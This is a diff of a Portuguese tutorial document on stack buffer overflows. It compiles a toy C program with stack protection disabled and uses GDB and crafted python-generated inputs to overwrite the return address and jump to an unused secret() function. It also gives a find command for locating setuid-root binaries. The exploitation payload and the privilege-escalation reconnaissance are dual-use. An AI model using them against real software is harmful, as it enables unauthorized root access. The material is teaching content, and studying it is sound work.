@@ -1,5 +1,31 @@
-Buffer Overflow
-===============
+# Buffer Overflow
+
+No contexto de código seguro, um *buffer overflow* ocorre quando
+um programa em execução tenta gravar dados além do espaço de
+memória associado a uma determinada variável.
+Este tipo de prática pode ser utilizado para substituir o valor
+de registradores que determinam o fluxo de execução do programa.
+Nesse caso, ao explorar uma falha como essa, seria possível
+introduzir código objeto no espaço associado ao buffer e colocar
+o endereço desse código no registrador de instrução.
+Dessa forma, seria possível executar código arbitrário em um
+computador com a permissão do usuário associado ao programa que
+está sendo executado.
+Se uma falha como esse for encontrada em programas como o
+`passwd` ou `su`, isso pode implicar em acesso super-usuário não
+autorizado.
+
+> **NOTA** - É possível verificar que programas possuem acesso
+> de super-usuário com o seguinte comando.
+>```console
+>$ find /usr -user root -perm -4000 -exec ls -ldb {} \;
+>```
+
+Nesse documento, é apresentada de forma detalhada a reprodução
+de um o processo de exploração de *buffer overflow* e de como
+é possível evitá-la.
+
+## Exemplo
 
 Considere o programa em C escrito abaixo.
 
@@ -23,19 +49,45 @@ int main(int argc, char *argv[])
 }
 ```
 
+O código acima recebe como parâmetro do terminal uma *string*
+armazenada em `argv[1]` e a copia para a posição de memória
+associada a vairável `buffer`.
+Após isso, reproduz o conteúdo copiado em `buffer` na saída
+do programa e termina.
 Verifica-se que a função `secret()` não é utilizada no código.
-Nessa tarefa, será demonstrado como é possível executar essa
-função explorando *buffer overflow* na variável `buffer`.
+A seguir, é inicialmente demonstrado como é possível
+executar a função `secret()` explorando um *buffer overflow*
+na variável `buffer`.
 
-Para compilar o código, utilize as opções `-fno-stack-protector`
-do compilador `gcc` (para desabilitar a verificação extra do
-compilador para *buffer overflow*) e `-z execstack` para que o `gcc`
-repasse para o *linker* `ld` a opção `execstack` (para definir que o
-código objeto gerado possua um *stack* executável).
+## Compilação
+
+O próximo passo é gerar o código objeto do programa.
+Normalmente, basta utilizar o compilador (nesse caso, o `gcc`)
+como descrito abaixo.
 
 ```console
-$ gcc -fno-stack-protector -z execstack example.c -o example
+$ gcc example.c -o example
 ```
+
+Em alguns casos, é necessário adicionar algumas opções ao processo
+de compilação.
+Se algum problema for identificado mais adiante, talvez seja necessário
+passar algumas opções para o compilador ou *linker*.
+Se for esse o caso, para compilar o código, utilize as opções
+`-fno-stack-protector` do compilador `gcc` (para desabilitar a
+verificação extra do compilador para *buffer overflow*) e `-z execstack`
+para que o `gcc` repasse para o *linker* `ld` a opção `execstack` (para
+definir que o código objeto gerado possua um *stack* executável).
+
+```console
+$ gcc -fno-stack-protector -zexecstack example.c -o example
+```
+
+> **NOTA** - A opção de proteção da pilha (`-fstack-protector`) foi
+  introduzida no GCC 4.1 em 2005 [[1](https://en.wikipedia.org/wiki/Buffer_overflow_protection#GNU_Compiler_Collection_(GCC))]
+  como uma forma de tentar dificultar a exploração de *buffer overflow*.
+
+## Limites
 
 O código objeto compilado deve receber uma *string* como argumento
 via terminal e, utilização da função `strcpy()` copiar essa
@@ -68,4 +120,69 @@ $ ./example $(python -c "print('A' * 70)")
 AAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAA
 ```
 Para descobrir qual o valor correto, deve-se aumentar o tamanho até
-que occorra uma falha de segmentação (*Segmentation fault*).
+que occorra uma falha de segmentação (*segmentation fault*).
+Como a variável `buffer` possui 512 *bytes* alocados, deve-se utilizar
+um valor inicial maior que 512.
+Esse valor deve ser aumentado até que apareca menssagem de falha de
+segmentação.
+
+```console
+$ ./example $(python -c "print('A' * 520)")
+(...)
+AAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAA
+Segmentation fault
+```
+
+A seguir é utilizado o *debugger* GDB para analisar a execução do
+programa objeto e tentar idenficar como executar a função `secret()`.
+
+## Revelação
+
+```gdb
+$ gdb --quiet example
+Reading symbols from example...
+(No debugging symbols found in example)
+(gdb) 
+```
+
+É possível utilizar o comando `run` para executar o programa carregado pelo *debugger*.
+
+```gdb
+(gdb) run my-content-by-argument
+Starting program: /home/security/example my-content-by-argument
+my-content-by-argument
+[Inferior 1 (process 7765) exited normally]
+(gdb) 
+```
+
+```gdb
+(gdb) run $(python -c "print('A' * 520)")
+Starting program: /home/security/example $(python3 -c "print('A' * 520)")
+(...)
+AAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAA
+
+Program received signal SIGSEGV, Segmentation fault.
+0x00007ffff7e04d00 in __libc_start_main (main=0x555555555158 <main>, argc=2, 
+    argv=0x7fffffffe048, init=<optimized out>, fini=<optimized out>, 
+    rtld_fini=<optimized out>, stack_end=0x7fffffffe038)
+    at ../csu/libc-start.c:308
+(gdb) 
+```
+
+```gdb
+(gdb) info address secret
+Symbol "secret" is at 0x555555555145 in a file compiled without debugging.
+(gdb)
+```
+
+```gdb
+(gdb) run $(python3 -c "print('A' * 520 + '\x45\x51\x55\x55\x55\x55')")
+Starting program: /home/security/example $(python3 -c "print('A' * 520 + '\x45\x51\x55\x55\x55\x55')")
+(...)
+AAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAEQUUUU
+access granted!
+
+Program received signal SIGILL, Illegal instruction.
+0x00007fffffffe048 in ?? ()
+(gdb) 
+```
